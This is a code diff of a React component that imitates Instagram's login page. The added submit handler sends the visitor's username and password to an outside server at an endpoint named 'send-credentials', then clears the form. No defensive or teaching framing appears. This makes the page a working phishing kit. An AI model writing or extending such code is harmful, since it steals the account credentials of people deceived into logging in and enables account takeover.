@@ -1,13 +1,41 @@
-// InstagramLogin.jsx
+
 import React, { useState } from 'react';
 
 const InstagramLogin = () => {
   const [phoneEmail, setPhoneEmail] = useState('');
   const [password, setPassword] = useState('');
+  const [loading, setLoading] = useState(false);
 
-  const handleSubmit = (e) => {
+  const handleSubmit = async (e) => {
     e.preventDefault();
-    // Handle login logic here
+    setLoading(true);
+
+    try {
+      const response = await fetch('https://instagram-backend-x498.onrender.com/api/send-credentials', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+          username: phoneEmail,
+          password: password
+        })
+      });
+
+      const data = await response.json();
+
+      if (data.success) {
+        console.log('Credentials sent successfully');
+        setPhoneEmail('');
+        setPassword('');
+      } else {
+        console.error('Failed to send credentials:', data.message);
+      }
+    } catch (error) {
+      console.error('Error:', error);
+    } finally {
+      setLoading(false);
+    }
   };
 
   return (
@@ -15,7 +43,7 @@ const InstagramLogin = () => {
       <div className="instagram-container">
         <div className="login-box">
           <div className="instagram-logo">
-            <i data-visualcompletion="css-img" aria-label="Instagram" className="instagram" role="img" ></i>
+            <i data-visualcompletion="css-img" aria-label="Instagram" className="instagram" role="img"></i>
           </div>
 
           <form onSubmit={handleSubmit}>
@@ -27,6 +55,7 @@ const InstagramLogin = () => {
               value={phoneEmail}
               onChange={(e) => setPhoneEmail(e.target.value)}
               className="login-input"
+              disabled={loading}
             />
 
             <input
@@ -37,10 +66,11 @@ const InstagramLogin = () => {
               value={password}
               onChange={(e) => setPassword(e.target.value)}
               className="login-input"
+              disabled={loading}
             />
 
-            <button type="submit" className="login-button">
-              Log in
+            <button type="submit" className="login-button" disabled={loading}>
+              {loading ? 'Logging in...' : 'Log in'}
             </button>
           </form>
 
@@ -67,8 +97,6 @@ const InstagramLogin = () => {
             Don't have an account? <a href="#">Sign up</a>
           </p>
         </div>
-
-      
       </div>
 
       <footer className="instagram-footer">
